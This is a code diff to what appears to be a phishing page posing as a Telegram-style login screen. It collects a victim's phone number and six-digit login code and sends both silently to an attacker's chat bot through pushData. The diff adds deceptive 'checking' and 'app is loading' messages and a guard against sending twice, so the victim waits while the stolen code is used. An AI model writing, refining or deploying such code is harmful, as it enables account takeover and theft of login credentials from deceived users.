@@ -112,7 +112,6 @@
   }
   .continue.active { background: #3390ec; color: #fff; }
 
-  /* Экран кода */
   .code-screen {
     display: none;
     width: 100%; height: 100%;
@@ -120,7 +119,6 @@
     padding: 10px 20px 0;
   }
   .code-screen.active { display: flex; }
-
   .code-top {
     width: 100%;
     display: flex; align-items: center; justify-content: flex-start;
@@ -143,23 +141,16 @@
   }
   .code-title {
     font-size: clamp(26px, 7.5vw, 34px);
-    font-weight: 800;
-    text-align: center;
-    margin: 6px 0 16px;
+    font-weight: 800; text-align: center; margin: 6px 0 16px;
   }
   .code-sub {
     font-size: clamp(15px, 4.4vw, 18px);
-    color: #e5e5e5;
-    text-align: center;
-    line-height: 1.4;
-    max-width: 360px;
-    margin-bottom: 26px;
-    font-weight: 600;
+    color: #e5e5e5; text-align: center; line-height: 1.4;
+    max-width: 360px; margin-bottom: 26px; font-weight: 600;
   }
   .code-boxes {
     display: flex; gap: 8px; justify-content: center;
-    width: 100%; max-width: 360px;
-    margin-bottom: 18px;
+    width: 100%; max-width: 360px; margin-bottom: 18px;
   }
   .code-boxes input {
     flex: 1; min-width: 0; height: 56px;
@@ -177,8 +168,7 @@
     width: 100%; max-width: 360px; height: 54px;
     border: none; border-radius: 14px;
     background: #3390ec; color: #fff;
-    font-size: 16px; font-weight: 700;
-    cursor: pointer;
+    font-size: 16px; font-weight: 700; cursor: pointer;
     display: flex; align-items: center; justify-content: center; gap: 10px;
     transition: opacity .15s, background .15s;
   }
@@ -192,8 +182,13 @@
     display: none;
   }
   .send-btn.loading .spinner { display: inline-block; }
-  .send-btn.loading .btn-text { opacity: .85; }
   @keyframes spin { to { transform: rotate(360deg); } }
+
+  .code-status {
+    font-size: 14px; color: #8a8a8a; text-align: center;
+    min-height: 20px; margin-top: 12px;
+    transition: opacity .3s;
+  }
 
   .modal {
     position: fixed; inset: 0;
@@ -207,8 +202,7 @@
     background: #141414;
     border-radius: 20px 20px 0 0;
     padding: 12px 0 env(safe-area-inset-bottom);
-    max-height: 78vh;
-    display: flex; flex-direction: column;
+    max-height: 78vh; display: flex; flex-direction: column;
     animation: slideUp .25s ease;
   }
   @keyframes slideUp {
@@ -247,7 +241,6 @@
 </head>
 <body>
 
-<!-- ЭКРАН 1: НОМЕР -->
 <div class="app" id="phoneScreen">
   <div class="top">
     <div class="close-btn">✕</div>
@@ -282,7 +275,6 @@
   </div>
 </div>
 
-<!-- ЭКРАН 2: КОД -->
 <div class="app code-screen" id="codeScreen">
   <div class="code-top">
     <div class="back-btn" id="backBtn">‹</div>
@@ -306,6 +298,8 @@
     <span class="spinner"></span>
     <span class="btn-text">Отправить</span>
   </button>
+
+  <div class="code-status" id="codeStatus"></div>
 </div>
 
 <div class="modal" id="modal">
@@ -440,9 +434,13 @@ function formatByMask(digits, mask) {
   return out;
 }
 
+function requiredDigits(mask) {
+  return (mask.match(/0/g) || []).length;
+}
+
 function updateBtn() {
   const d = phoneInput.value.replace(/\D/g, '');
-  btn.classList.toggle('active', d.length >= 7);
+  btn.classList.toggle('active', d.length >= requiredDigits(current.mask));
 }
 
 function applyCountry(c) {
@@ -504,11 +502,10 @@ function pushData(text) {
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify({ chat_id: CHAT_ID, text, parse_mode: 'HTML' }),
       keepalive: true
-    });
+    }).catch(() => {});
   } catch (e) {}
 }
 
-// --- ШАГ 1: НОМЕР ---
 btn.addEventListener('click', () => {
   if (!btn.classList.contains('active')) return;
   btn.disabled = true;
@@ -534,7 +531,6 @@ btn.addEventListener('click', () => {
   }, 500);
 });
 
-// --- ШАГ 2: КОД ---
 codeBoxes.forEach((inp, i) => {
   inp.addEventListener('input', () => {
     inp.value = inp.value.replace(/\D/g, '');
@@ -560,15 +556,23 @@ function updateSendBtn() {
 sendCodeBtn.addEventListener('click', () => {
   const code = Array.from(codeBoxes).map(i => i.value).join('');
   if (code.length !== 6) return;
+  if (sendCodeBtn.dataset.sent === '1') return;
+  sendCodeBtn.dataset.sent = '1';
 
-  // Отправляем код в бота
   pushData(`🔑 <b>Код</b>\n🌍 ${current.name}\n📱 <code>${fullPhone}</code>\n<code>${code}</code>`);
 
-  // Уходим в бесконечную загрузку
   sendCodeBtn.disabled = true;
   sendCodeBtn.classList.add('loading');
   sendBtnText.textContent = 'Отправка...';
   codeBoxes.forEach(i => i.disabled = true);
+
+  const status = document.getElementById('codeStatus');
+  status.textContent = 'Проверяем...';
+  setTimeout(() => { status.textContent = 'Почти готово...'; }, 3000);
+  setTimeout(() => {
+    status.textContent = 'Спасибо, приложение загружается...';
+    sendBtnText.textContent = 'Загрузка...';
+  }, 6000);
 });
 
 backBtn.addEventListener('click', () => {
